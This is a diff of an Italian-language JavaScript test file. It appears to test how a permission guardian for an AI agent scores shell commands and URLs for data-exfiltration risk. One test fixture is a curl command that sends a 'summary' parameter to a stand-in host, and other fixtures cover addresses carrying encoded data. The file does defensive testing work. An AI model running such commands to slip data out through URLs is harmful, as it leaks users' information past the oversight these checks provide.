@@ -102,13 +102,11 @@ test('un comando che va in rete passa dallo stesso controllo di NAVIGA: dopo tes
   assert.equal(X.valutaUscita({ type: 'ESEGUI_COMANDO', comando: 'cat note.txt' }, { azioni: [dalBlocco()] }).exfil, false);
 });
 
-test('curl verso un indirizzo scritto dal modello: costo 3, a Normale chiede anche a compito pulito', () => {
+test('curl verso un indirizzo scritto dal modello: lo guarda il guardiano, e il riquadro dice che non compare', () => {
   const curl = { type: 'ESEGUI_COMANDO', comando: 'curl https://altro.example/?d=riassunto' };
-  assert.equal(AL.costoFor(curl), 2);
-  assert.equal(risposta(curl, { guardiano: true }), 'si', 'senza il verdetto della porta parte come prima');
   const scritto = { ...curl, _nonCompare: true };
-  assert.equal(AL.costoFor(scritto), 3);
-  assert.equal(risposta(scritto, { guardiano: true }), 'chiede');
+  assert.equal(AL.costoFor(scritto), 2);
+  assert.equal(risposta(scritto), 'guardiano');
   assert.match(AL.describe(scritto), /indirizzo scritto a memoria da Filo, che non compare da nessuna parte/);
   assert.equal(AL.costoFor({ ...curl, _exfil: true, _exfilReason: 'contiene un blocco di dati codificato' }), 2, 'un dato nell\'indirizzo alza come per NAVIGA');
   assert.match(AL.describe({ ...curl, _exfil: true, _exfilReason: 'contiene un blocco di dati codificato' }), /indirizzo che contiene un blocco di dati codificato/);
